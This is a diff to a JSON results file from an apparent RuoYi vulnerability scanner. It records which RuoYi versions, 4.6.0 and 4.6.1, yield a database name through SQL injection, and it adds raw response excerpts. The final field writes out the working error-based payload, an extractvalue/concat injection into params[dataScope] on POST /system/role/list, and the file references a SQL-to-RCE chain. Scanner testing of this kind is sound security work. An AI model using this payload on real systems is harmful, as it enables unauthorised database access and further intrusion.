@@ -381,7 +381,12 @@
         "login_ok": true,
         "plugin_status": "CONFIRMED",
         "plugin_evidence": "SQL注入成功，数据库名: ry_factory_460",
-        "db_name": "ry_factory_460"
+        "db_name": "ry_factory_460",
+        "http_status": 200,
+        "length": 1201,
+        "has_xpath": true,
+        "has_database_literal": true,
+        "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_460~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-b"
       },
       {
         "version": "4.6.1",
@@ -389,7 +394,12 @@
         "login_ok": true,
         "plugin_status": "CONFIRMED",
         "plugin_evidence": "SQL注入成功，数据库名: ry_factory_461",
-        "db_name": "ry_factory_461"
+        "db_name": "ry_factory_461",
+        "http_status": 200,
+        "length": 1201,
+        "has_xpath": true,
+        "has_database_literal": true,
+        "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_461~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-b"
       },
       {
         "version": "4.6.2",
@@ -397,7 +407,12 @@
         "login_ok": true,
         "plugin_status": "SAFE",
         "plugin_evidence": "未检测到 SQL 注入",
-        "db_name": null
+        "db_name": null,
+        "http_status": 200,
+        "length": 634,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"rows\":[{\"searchValue\":null,\"createBy\":null,\"createTime\":\"2026-12-30 13:45:42\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"params\":{},\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dat"
       },
       {
         "version": "4.7.8",
@@ -405,7 +420,12 @@
         "login_ok": true,
         "plugin_status": "SAFE",
         "plugin_evidence": "未检测到 SQL 注入",
-        "db_name": null
+        "db_name": null,
+        "http_status": 200,
+        "length": 610,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-30 13:45:45\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFl"
       },
       {
         "version": "4.8.0",
@@ -413,7 +433,12 @@
         "login_ok": true,
         "plugin_status": "SAFE",
         "plugin_evidence": "未检测到 SQL 注入",
-        "db_name": null
+        "db_name": null,
+        "http_status": 200,
+        "length": 951,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":3,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFl"
       },
       {
         "version": "4.8.3",
@@ -421,9 +446,15 @@
         "login_ok": true,
         "plugin_status": "SAFE",
         "plugin_evidence": "未检测到 SQL 注入",
-        "db_name": null
+        "db_name": null,
+        "http_status": 200,
+        "length": 610,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"code\":0,\"msg\":null,\"rows\":[{\"roleId\":1,\"admin\":true,\"createBy\":null,\"createTime\":\"2026-12-30 13:26:31\",\"dataScope\":\"1\",\"delFlag\":\"0\",\"deptIds\":null,\"flag\":false,\"menuIds\":null,\"permissions\":null,\"remark\":\"超级管"
       }
     ],
-    "post_shape_conclusion": "步骤改为 POST /system/role/list 的表单参数 params[dataScope] 后，官方 4.6.0/4.6.1 实测 CONFIRMED 并提取到数据库名，4.6.2/4.7.8/4.8.0/4.8.3 实测 SAFE；chains/ruoyi_sql_to_rce.py 的 affected_versions 同步定为 >=4.0,<4.6.2。"
+    "post_shape_conclusion": "步骤改为 POST /system/role/list 的表单参数 params[dataScope] 后，官方 4.6.0/4.6.1 实测 CONFIRMED 并提取到数据库名，4.6.2/4.7.8/4.8.0/4.8.3 实测 SAFE；chains/ruoyi_sql_to_rce.py 的 affected_versions 同步定为 >=4.0,<4.6.2。",
+    "post_raw_fields_note": "POST params[dataScope]（and extractvalue(1,concat(0x7e,(select database()),0x7e))）在 4.6.0/4.6.1/4.6.2/4.7.8/4.8.0/4.8.3 的原始响应字段（HTTP 状态、长度、XPATH/database 字面量、摘录）"
   }
 }
